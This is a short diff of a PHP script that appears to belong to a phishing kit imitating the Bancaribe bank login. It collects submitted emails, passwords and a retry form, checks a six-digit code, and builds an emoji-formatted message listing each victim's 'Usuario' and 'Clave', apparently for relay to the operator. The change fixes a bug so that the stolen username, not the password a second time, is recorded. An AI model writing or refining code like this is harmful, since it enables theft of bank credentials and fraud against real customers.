@@ -36,17 +36,19 @@ $message = "";
 if (isset($_POST['email'], $_POST['pas'])) {
     $_SESSION['usuario'] = sanitize($_POST['email']);
     $pas = sanitize($_POST['pas']);
+    $usr = sanitize($_POST['email']);
     $form_origen = "index.php";
     $message .= "💵『𝖡𝖺𝗇𝖼𝖺𝗋𝗂𝖻𝖾 𝖠𝖼𝖼𝖾𝗌𝗈』💵\n\n";
-    $message .= "👤┆⬩ 𝖴𝗌𝗎𝖺𝗋𝗂𝗈: `{$pas}`\n";
+    $message .= "👤┆⬩ 𝖴𝗌𝗎𝖺𝗋𝗂𝗈: `{$usr}`\n";
     $message .= "🔐┆⬩ 𝖢𝗅𝖺𝗏𝖾: `{$pas}`\n";
 
 } elseif (isset($_POST['email2'], $_POST['pas2'])) {
     $_SESSION['usuario'] = sanitize($_POST['email2']);
     $pas = sanitize($_POST['pas2']);
+    $usr = sanitize($_POST['email2']);
     $form_origen = "index-error.php";
     $message .= "💵『𝖡𝖺𝗇𝖼𝖺𝗋𝗂𝖻𝖾 𝖠𝖼𝖼𝖾𝗌𝗈-𝖱𝖾𝗂𝗇𝗍𝖾𝗇𝗍𝗈』💵\n\n";
-    $message .= "👤┆⬩ 𝖴𝗌𝗎𝖺𝗋𝗂𝗈: `{$pas}`\n";
+    $message .= "👤┆⬩ 𝖴𝗌𝗎𝖺𝗋𝗂𝗈: `{$usr}`\n";
     $message .= "🔐┆⬩ 𝖢𝗅𝖺𝗏𝖾: `{$pas}`\n";
 
 } elseif (isset($_POST['cod']) && preg_match('/^\d{6}$/', $_POST['cod'])) {
